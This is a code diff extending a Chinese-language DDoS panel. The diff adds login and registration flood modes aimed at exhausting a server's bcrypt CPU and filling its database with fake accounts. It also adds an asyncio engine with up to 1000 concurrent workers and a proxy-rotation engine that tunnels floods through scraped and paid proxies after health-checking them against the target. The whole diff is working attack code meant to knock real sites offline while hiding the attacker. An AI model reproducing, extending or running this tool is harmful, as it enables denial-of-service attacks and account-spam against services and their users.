@@ -9,6 +9,7 @@ DDoS 压力测试面板 v4.0 — 代理池轮换版
 
 import json
 import os
+import asyncio as _asyncio
 import random
 import resource
 import socket
@@ -33,7 +34,7 @@ try:
 except (ValueError, OSError):
     FD_LIMIT = 256
 
-SAFE_CONCURRENCY = max(10, (FD_LIMIT - 128) // 2)  # 允许更高并发（每个worker需要2个fd：代理+目标）
+SAFE_CONCURRENCY = min(1000, max(10, (FD_LIMIT - 128) // 2))  # 上限1000（约512MB线程栈，macOS可承受）
 
 HOST = "127.0.0.1"
 PORT = int(os.environ.get("DDPANEL_PORT", "8765"))
@@ -44,6 +45,8 @@ PROXY_API = "https://proxy.scdn.io/api/get_proxy.php"
 ATTACK_METHODS = {
     "GET":      {"name": "GET Flood",   "desc": "标准 GET 洪水 + 随机参数", "icon": "🌊"},
     "POST":     {"name": "POST Flood",  "desc": "POST 洪水 + 随机表单数据", "icon": "📤"},
+    "LOGIN":    {"name": "登录接口轰炸", "desc": "POST /auth/login JSON 爆破，打 bcrypt CPU", "icon": "🔑"},
+    "REGISTER": {"name": "注册接口轰炸", "desc": "POST /api/auth/register 真实建号，bcrypt+DB写入", "icon": "📝"},
     "RANDOM":   {"name": "随机 UA 绕过","desc": "随机切换 UA/Referer/Accept 模拟多客户端", "icon": "🎭"},
     "BOT":      {"name": "Bot 绕过",    "desc": "模拟 Googlebot/Bingbot 搜索引擎爬虫", "icon": "🤖"},
     "STRESS":   {"name": "混合压力",    "desc": "GET+POST+随机IP头 混合攻击", "icon": "💣"},
@@ -99,6 +102,9 @@ PROXY_SOURCES = [
     ("zdaye.com",    "html",  "https://www.zdaye.com/free/3/",          "table"),
     ("rinuo.com",    "html",  "https://www.rinuo.com/free/proxy",       "table"),
 ]
+
+# 站大爷付费 API 提取链接（用户从 zdaye.com 后台复制粘贴，用 /api/proxy/set-source 设置）
+CUSTOM_PROXY_URL = ""  # 例: https://www.zdaye.com/ShortProxy/api?api=XXX&num=100
 
 
 def _parse_ip_port(raw):
@@ -233,11 +239,8 @@ class ProxyManager:
             print(f"[代理池] 刷新完成: {total} 个可用代理 (新收 {len(all_proxies)}/{total} 总计)")
 
     def get_proxy(self):
-        """轮询获取一个代理"""
+        """轮询获取一个代理（不自动 refresh）"""
         with self._lock:
-            # 低于20个自动触发刷新（间隔≥15秒防抖）
-            if len(self._proxies) < 20 and time.time() - self._last_fetch > 15:
-                threading.Thread(target=self.refresh, daemon=True).start()
             if not self._proxies:
                 return None
             if self._index >= len(self._proxies):
@@ -247,15 +250,57 @@ class ProxyManager:
             return proxy
 
     def mark_bad(self, proxy):
-        """标记代理失效"""
+        """标记代理失效（不再自动 refresh，由攻击循环负责补充）"""
         with self._lock:
             self._bad_proxies.add(proxy)
             if proxy in self._proxies:
                 self._proxies.remove(proxy)
-            # 低于20个自动刷新
-            if len(self._proxies) < 20:
-                print(f"[代理池] 仅剩 {len(self._proxies)} 个，自动刷新...")
-                threading.Thread(target=self.refresh, daemon=True).start()
+
+    def verify_proxies(self, target_host=None, target_port=443, max_keep=400):
+        """asyncio 并发验证代理（CONNECT 隧道测试），只保留能转发到目标的"""
+        proxies = list(self._proxies)[:2000]  # 最多测2000个
+        if not proxies:
+            return 0
+
+        async def _test_one(proxy, sem):
+            async with sem:
+                host, port = proxy
+                try:
+                    reader, writer = await _asyncio.wait_for(
+                        _asyncio.open_connection(host, port), timeout=2.0)
+                    # 发送 CONNECT 隧道请求
+                    connect_req = (f"CONNECT {target_host}:{target_port} HTTP/1.1\r\n"
+                                   f"Host: {target_host}:{target_port}\r\n\r\n").encode()
+                    writer.write(connect_req)
+                    await _asyncio.wait_for(writer.drain(), timeout=2.0)
+                    resp = await _asyncio.wait_for(reader.readuntil(b"\r\n\r\n"), timeout=3.0)
+                    writer.close()
+                    try:
+                        await writer.wait_closed()
+                    except Exception:
+                        pass
+                    ok = b" 200" in resp.split(b"\r\n")[0]
+                    return proxy, ok
+                except Exception:
+                    return proxy, False
+
+        async def _run_all():
+            sem = _asyncio.Semaphore(500)  # 事件循环内创建
+            tasks = [_test_one(p, sem) for p in proxies]
+            results = await _asyncio.gather(*tasks)
+            alive = [p for p, ok in results if ok][:max_keep]
+            with self._lock:
+                self._proxies = alive
+                self._bad_proxies.clear()
+                self._index = 0
+            print(f"[代理池] CONNECT 健康检查: {len(proxies)} 个中 {len(alive)} 个可转发到目标", flush=True)
+            return len(alive)
+
+        try:
+            return _asyncio.run(_run_all())
+        except Exception as e:
+            print(f"[代理池] 健康检查异常: {e}", flush=True)
+            return 0
 
     def should_refresh(self):
         return time.time() - self._last_fetch > self._fetch_interval
@@ -831,6 +876,24 @@ def build_headers(method, host):
         h["Cookie"] = _rand_cookies()
         h["Referer"] = random.choice(REFERERS) + _rand_str(8)
 
+    elif method == "LOGIN":
+        h["User-Agent"] = random.choice(UA_POOL[:8])
+        h["Accept"] = "application/json"
+        h["Content-Type"] = "application/json"
+        h["Accept-Language"] = random.choice(["en-US,en;q=0.9", "zh-CN,zh;q=0.9"])
+        h["Origin"] = "https://" + host
+        h["Referer"] = f"https://{host}/"
+        h["X-Requested-With"] = "XMLHttpRequest"
+
+    elif method == "REGISTER":
+        h["User-Agent"] = random.choice(UA_POOL[:8])
+        h["Accept"] = "application/json"
+        h["Content-Type"] = "application/json"
+        h["Accept-Language"] = random.choice(["en-US,en;q=0.9", "zh-CN,zh;q=0.9"])
+        h["Origin"] = "https://" + host
+        h["Referer"] = f"https://{host}/"
+        h["X-Requested-With"] = "XMLHttpRequest"
+
     elif method == "NULL":
         h["User-Agent"] = ""
         h["Accept"] = ""
@@ -985,30 +1048,49 @@ def worker_loop(target_parsed, method, deadline, timeout, use_proxy):
                 time.sleep(jitter)
 
             # 构造路径和 body
-            if method in ("GET", "RANDOM", "BOT", "COOKIE", "NULL", "STRESS"):
+            if method == "LOGIN":
+                # 登录接口轰炸：POST /api/auth/login + JSON 爆破（bcrypt CPU 密集）
+                path = "/api/auth/login"
+                body = json.dumps({
+                    "username": _rand_str(10),
+                    "password": _rand_str(16),
+                }).encode()
+                actual_method = "POST"
+            elif method == "REGISTER":
+                # 注册接口轰炸：真实创建用户，bcrypt + DB INSERT
+                path = "/api/auth/register"
+                pw = _rand_str(16)
+                body = json.dumps({
+                    "username": _rand_str(12),
+                    "password": pw,
+                    "password_again": pw,
+                }).encode()
+                actual_method = "POST"
+            elif method in ("GET", "RANDOM", "BOT", "COOKIE", "NULL", "STRESS"):
                 sep = "&" if "?" in base_path else "?"
                 path = base_path + sep + _rand_params()
                 body = None
+                actual_method = "GET" if method != "POST" else method
             elif method == "POST":
                 sep = "&" if "?" in base_path and random.random() > 0.5 else "?"
                 path = base_path + sep + _rand_params() if random.random() > 0.5 else base_path
                 body = urllib.parse.urlencode({_rand_str(8): _rand_str(20)}).encode()
+                actual_method = "POST"
             else:
                 path = base_path
                 body = None
+                actual_method = "GET"
 
             headers = build_headers(method, target_host)
             code, size, latency, err = make_request(
-                conn, method, path, headers, body, use_proxy and not target_ssl,
+                conn, actual_method, path, headers, body, use_proxy and not target_ssl,
                 (target_host, target_port))
 
-            # 记录结果
+            # 记录结果：收到任何 HTTP 状态码（含 401/403/429）都算请求已到达并被处理
             with STATE.lock:
                 STATE.completed += 1
-                if 200 <= code < 400:
+                if code > 0:
                     STATE.succeeded += 1
-                elif code > 0:
-                    STATE.failed += 1
                 else:
                     STATE.failed += 1
                     STATE.conn_errors += 1
@@ -1051,6 +1133,249 @@ def worker_loop(target_parsed, method, deadline, timeout, use_proxy):
         except Exception: pass
 
 
+# ========== asyncio 异步引擎（直连模式，提速5-10倍） ==========
+def _build_http_request(method, path, headers, body):
+    """构造原始 HTTP/1.1 请求字节"""
+    lines = [f"{method} {path} HTTP/1.1"]
+    for k, v in headers.items():
+        lines.append(f"{k}: {v}")
+    if body:
+        lines.append(f"Content-Length: {len(body)}")
+    lines.append("Connection: close")
+    lines.append("")
+    lines.append("")
+    req = "\r\n".join(lines).encode("utf-8")
+    if body:
+        req += body
+    return req
+
+
+async def _async_one_shot(target_host, target_port, target_ssl, method, path, headers, body, timeout):
+    """单次请求：连接 → 发送 → 读状态行 → 关闭。返回 (code, latency_ms)"""
+    t0 = time.perf_counter()
+    try:
+        ssl_ctx = SSL_CONTEXT if target_ssl else None
+        reader, writer = await _asyncio.wait_for(
+            _asyncio.open_connection(target_host, target_port, ssl=ssl_ctx),
+            timeout=timeout)
+        try:
+            req = _build_http_request(method, path, headers, body)
+            writer.write(req)
+            await _asyncio.wait_for(writer.drain(), timeout=timeout)
+            # 只读状态行，不读 body
+            status_line = await _asyncio.wait_for(reader.readline(), timeout=timeout)
+            parts = status_line.decode("utf-8", "ignore").split(" ")
+            code = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 0
+            latency = round((time.perf_counter() - t0) * 1000, 2)
+            return code, latency
+        finally:
+            writer.close()
+            try:
+                await writer.wait_closed()
+            except Exception:
+                pass
+    except Exception:
+        latency = round((time.perf_counter() - t0) * 1000, 2)
+        return 0, latency
+
+
+async def _async_worker(target_host, target_port, target_ssl, method, base_path, deadline, timeout):
+    """异步 worker：持续单发请求，事件循环统一调度"""
+
+    while not STATE.cancel.is_set() and time.monotonic() < deadline:
+        # 路径/body 构造（与线程版一致）
+        if method == "LOGIN":
+            path = "/api/auth/login"
+            body = json.dumps({"username": _rand_str(10), "password": _rand_str(16)}).encode()
+            actual_method = "POST"
+        elif method == "REGISTER":
+            path = "/api/auth/register"
+            pw = _rand_str(16)
+            body = json.dumps({"username": _rand_str(12), "password": pw, "password_again": pw}).encode()
+            actual_method = "POST"
+        else:
+            sep = "&" if "?" in (base_path or "") else "?"
+            path = base_path + sep + _rand_params()
+            body = None
+            actual_method = "GET" if method != "POST" else "POST"
+
+        headers = build_headers(method, target_host)
+        code, latency = await _async_one_shot(
+            target_host, target_port, target_ssl, actual_method, path, headers, body, timeout)
+        with STATE.lock:
+            STATE.completed += 1
+            if code > 0:
+                STATE.succeeded += 1
+                STATE.latencies.append(latency)
+            else:
+                STATE.failed += 1
+                STATE.conn_errors += 1
+                STATE.latencies.append(latency)
+            STATE.status_codes[str(code)] = STATE.status_codes.get(str(code), 0) + 1
+
+
+def run_async_attack(target_host, target_port, target_ssl, method, base_path, duration, timeout, concurrency):
+    """在独立线程中运行 asyncio 事件循环"""
+    deadline = time.monotonic() + duration
+
+    async def main():
+        tasks = [
+            _asyncio.create_task(
+                _async_worker(target_host, target_port, target_ssl, method, base_path, deadline, timeout))
+            for _ in range(concurrency)
+        ]
+        await _asyncio.gather(*tasks, return_exceptions=True)
+
+    try:
+        _asyncio.run(main())
+    except Exception as exc:
+        with STATE.lock:
+            STATE.error = str(exc)
+
+
+# ========== asyncio 代理引擎 ==========
+async def _async_proxy_one_shot(proxy, target_host, target_port, target_ssl, method, path, headers, body, timeout):
+    """通过 HTTP 代理单发请求：CONNECT隧道 → 可选SSL → 发请求 → 读状态行"""
+    t0 = time.perf_counter()
+    proxy_host, proxy_port = proxy
+    reader = writer = None
+    try:
+        # 1. 连接代理（明文 HTTP）
+        reader, writer = await _asyncio.wait_for(
+            _asyncio.open_connection(proxy_host, proxy_port), timeout=timeout)
+
+        # 2. HTTPS 目标 → CONNECT 隧道
+        if target_ssl:
+            connect_req = (f"CONNECT {target_host}:{target_port} HTTP/1.1\r\n"
+                           f"Host: {target_host}:{target_port}\r\n"
+                           f"User-Agent: {random.choice(UA_POOL[:8])}\r\n\r\n").encode()
+            writer.write(connect_req)
+            await _asyncio.wait_for(writer.drain(), timeout=timeout)
+            resp = await _asyncio.wait_for(reader.readuntil(b"\r\n\r\n"), timeout=timeout)
+            if b" 200" not in resp.split(b"\r\n")[0]:
+                latency = round((time.perf_counter() - t0) * 1000, 2)
+                return 0, latency
+
+            # 3. 隧道上 SSL 握手（Python 3.9: loop.start_tls）
+            loop = _asyncio.get_running_loop()
+            transport = writer.transport
+            protocol = writer._protocol if hasattr(writer, "_protocol") else None
+            if protocol is None:
+                # 兼容处理：直接关闭
+                latency = round((time.perf_counter() - t0) * 1000, 2)
+                return 0, latency
+            try:
+                new_transport = await _asyncio.wait_for(
+                    loop.start_tls(transport, protocol, SSL_CONTEXT, server_hostname=target_host),
+                    timeout=timeout)
+            except Exception:
+                latency = round((time.perf_counter() - t0) * 1000, 2)
+                return 0, latency
+            new_reader = _asyncio.StreamReader()
+            new_writer = _asyncio.StreamWriter(new_transport, protocol, new_reader, loop)
+            reader, writer = new_reader, new_writer
+
+        # 4. 构造并发送请求
+        if target_ssl:
+            req_path = path
+        else:
+            # HTTP 目标：代理需要完整 URL
+            req_path = f"http://{target_host}:{target_port}{path}"
+        req = _build_http_request(method, req_path, headers, body)
+        writer.write(req)
+        await _asyncio.wait_for(writer.drain(), timeout=timeout)
+        status_line = await _asyncio.wait_for(reader.readline(), timeout=timeout)
+        parts = status_line.decode("utf-8", "ignore").split(" ")
+        code = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 0
+        latency = round((time.perf_counter() - t0) * 1000, 2)
+        return code, latency
+    except Exception:
+        latency = round((time.perf_counter() - t0) * 1000, 2)
+        return 0, latency
+    finally:
+        if writer is not None:
+            try:
+                writer.close()
+            except Exception:
+                pass
+
+
+async def _async_proxy_worker(target_host, target_port, target_ssl, method, base_path, deadline, timeout):
+    """异步代理 worker：代理轮换 + 单发请求"""
+    while not STATE.cancel.is_set() and time.monotonic() < deadline:
+        # 路径/body 构造（与线程版一致）
+        if method == "LOGIN":
+            path = "/api/auth/login"
+            body = json.dumps({"username": _rand_str(10), "password": _rand_str(16)}).encode()
+            actual_method = "POST"
+        elif method == "REGISTER":
+            path = "/api/auth/register"
+            pw = _rand_str(16)
+            body = json.dumps({"username": _rand_str(12), "password": pw, "password_again": pw}).encode()
+            actual_method = "POST"
+        else:
+            sep = "&" if "?" in (base_path or "") else "?"
+            path = base_path + sep + _rand_params()
+            body = None
+            actual_method = "GET" if method != "POST" else "POST"
+
+        headers = build_headers(method, target_host)
+
+        # 拿代理
+        proxy = PROXY_MGR.get_proxy()
+        if proxy is None:
+            # 代理耗尽：线程中刷新 + 健康检查补充
+            await _asyncio.sleep(0.5)
+
+            def _replenish():
+                PROXY_MGR.refresh()
+                PROXY_MGR.verify_proxies(target_host=target_host, target_port=target_port, max_keep=300)
+
+            try:
+                await _asyncio.to_thread(_replenish)
+            except Exception:
+                pass
+            continue
+
+        code, latency = await _async_proxy_one_shot(
+            proxy, target_host, target_port, target_ssl, actual_method, path, headers, body, timeout)
+
+        if code == 0:
+            PROXY_MGR.mark_bad(proxy)
+            with STATE.lock:
+                STATE.proxy_switches += 1
+
+        with STATE.lock:
+            STATE.completed += 1
+            if code > 0:
+                STATE.succeeded += 1
+                STATE.latencies.append(latency)
+            else:
+                STATE.failed += 1
+                STATE.conn_errors += 1
+                STATE.latencies.append(latency)
+            STATE.status_codes[str(code)] = STATE.status_codes.get(str(code), 0) + 1
+
+
+def run_async_proxy_attack(target_host, target_port, target_ssl, method, base_path, duration, timeout, concurrency):
+    """异步代理引擎主控"""
+    deadline = time.monotonic() + duration
+
+    async def main():
+        tasks = [
+            _asyncio.create_task(
+                _async_proxy_worker(target_host, target_port, target_ssl, method, base_path, deadline, timeout))
+            for _ in range(concurrency)
+        ]
+        await _asyncio.gather(*tasks, return_exceptions=True)
+
+    try:
+        _asyncio.run(main())
+    except Exception as exc:
+        with STATE.lock:
+            STATE.error = str(exc)
+
+
 # ========== 攻击主控 ==========
 def run_attack(config):
     target = config["target"]
@@ -1069,11 +1394,28 @@ def run_attack(config):
     target_port = target_parsed.port or (443 if target_parsed.scheme == "https" else 80)
     target_ssl = target_parsed.scheme == "https"
 
-    # 如果启用代理，先刷新代理池
+    # 代理初始化：健康检查完成后再开始攻击
     if use_proxy:
-        PROXY_MGR.refresh()
+        proxy_ready = threading.Event()
+
+        def _proxy_init():
+            try:
+                PROXY_MGR.refresh()
+                PROXY_MGR.verify_proxies(target_host=target_host, target_port=target_port, max_keep=400)
+                with STATE.lock:
+                    STATE.proxy_count = PROXY_MGR.count
+                print(f"[代理] 健康代理: {PROXY_MGR.count}", flush=True)
+            except Exception as e:
+                print(f"[代理] 初始化异常: {e}", flush=True)
+            finally:
+                proxy_ready.set()
+
+        threading.Thread(target=_proxy_init, daemon=True).start()
         STATE.proxy_count = PROXY_MGR.count
-        print(f"[代理] 启用代理模式，可用代理: {STATE.proxy_count}")
+        # 最多等 45 秒健康检查
+        proxy_ready.wait(timeout=45)
+        with STATE.lock:
+            STATE.proxy_count = PROXY_MGR.count
 
     # 攻击前连通性检查（代理模式用代理检查）
     try:
@@ -1102,24 +1444,30 @@ def run_attack(config):
 
     deadline = time.monotonic() + duration
 
-    try:
-        with ThreadPoolExecutor(max_workers=concurrency, thread_name_prefix="ddos") as executor:
-            futures = [
-                executor.submit(worker_loop, target_parsed, method, deadline, timeout, use_proxy)
-                for _ in range(concurrency)
-            ]
-            for future in as_completed(futures):
-                try: future.result()
-                except Exception: pass
+    base_path = target_parsed.path or "/"
+    if target_parsed.query:
+        base_path += "?" + target_parsed.query
 
-        with STATE.lock:
-            STATE.status = "stopped" if STATE.cancel.is_set() else "completed"
-            STATE.finished_at = time.time()
+    # 直连 → asyncio 直连引擎；代理 → asyncio 代理引擎（都是异步，快5-10倍）
+    try:
+        if use_proxy:
+            print(f"[引擎] asyncio 代理引擎，并发 {concurrency}")
+            run_async_proxy_attack(target_host, target_port, target_ssl, method,
+                                   base_path, duration, timeout, concurrency)
+        else:
+            print(f"[引擎] asyncio 直连引擎，并发 {concurrency}")
+            run_async_attack(target_host, target_port, target_ssl, method,
+                             base_path, duration, timeout, concurrency)
     except Exception as exc:
         with STATE.lock:
             STATE.status = "failed"
             STATE.error = str(exc)
             STATE.finished_at = time.time()
+        return
+
+    with STATE.lock:
+        STATE.status = "stopped" if STATE.cancel.is_set() else "completed"
+        STATE.finished_at = time.time()
 
 
 # ========== 参数验证 ==========
@@ -1229,6 +1577,18 @@ class Handler(BaseHTTPRequestHandler):
             STATE.cancel.set()
             L4_STATE.cancel.set()
             self._json(200, {"message": "停止信号已发送"})
+            return
+        if self.path == "/api/proxy/set-source":
+            try:
+                length = int(self.headers.get("Content-Length", "0"))
+                payload = json.loads(self.rfile.read(length)) if length else {}
+                global CUSTOM_PROXY_URL
+                CUSTOM_PROXY_URL = str(payload.get("url", "")).strip()
+                if CUSTOM_PROXY_URL:
+                    threading.Thread(target=PROXY_MGR.refresh, daemon=True).start()
+                self._json(200, {"message": "代理源已更新，正在抓取...", "url": CUSTOM_PROXY_URL})
+            except Exception as exc:
+                self._json(400, {"error": str(exc)})
             return
         if self.path == "/api/refresh-proxy":
             threading.Thread(target=PROXY_MGR.refresh, daemon=True).start()
